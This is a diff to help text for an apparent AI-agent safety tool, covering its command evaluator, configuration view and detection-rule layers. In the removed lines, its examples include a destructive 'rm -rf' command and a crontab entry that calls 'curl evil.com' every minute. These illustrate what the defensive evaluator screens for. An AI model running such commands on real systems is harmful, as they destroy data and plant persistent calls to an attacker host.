@@ -68,19 +68,20 @@ Args:
 Runs a command through the safety evaluator WITHOUT executing it.
 Returns: risk level, risk dimensions, explanation, recommendation, suggested alternative.
 
-If the command is pre-approved (bypassed), returns immediately without calling the LLM.
-Requires LLM safety evaluator to be enabled.
+Applies the configured safety strategy. Dry runs have no associated user intent
+and cannot qualify for System One early read approval. A configured complexity
+precheck can run before command bypass. Requires the LLM safety evaluator.
 
-Example: security_evaluate(tool="bash", command="rm -rf /tmp/data")
-Example: security_evaluate(tool="write", args='{"file_path":"/etc/crontab","content":"* * * * * curl evil.com"}')`,
+Example: security_evaluate(tool="shell", command="systemctl status example.service")
+Example: security_evaluate(tool="read", args='{"path":"/development/README.md"}')`,
 
   security_config: `security_config — View Active Configuration
 
 No args.
 
 Shows the active Warden configuration (read-only):
-  - Safety evaluator: action mode, thresholds, enabled status
-  - Output sanitizer: action mode, enabled status
+  - Safety evaluator: strategy, action mode, thresholds, enabled status
+  - Output sanitizer: System One output veto, action mode, enabled status
   - Blocked file paths
   - Active detection categories
   - LLM endpoints (URLs only — API keys are masked)
@@ -89,7 +90,7 @@ Shows the active Warden configuration (read-only):
   - Audit log settings
   - Indirect execution prevention settings
 
-Sensitive values (API keys, tokens, passwords) are always masked.`,
+API key fields are masked. Keep credentials out of provider URLs.`,
 
   security_rules: `security_rules — Manage Detection Rules
 
@@ -103,7 +104,7 @@ Args:
   redactTemplate (optional) — Replacement text (for add/edit, default: "****")
 
 Three-layer rule architecture:
-  Layer 1 — Built-in: ${">"}70 patterns, immutable, cannot be altered.
+  Layer 1 — Built-in: read-only; use configuration to disable patterns.
   Layer 2 — User: Defined in config files, immutable at runtime.
   Layer 3 — AI: Managed by this tool, session-only, not persisted.
 
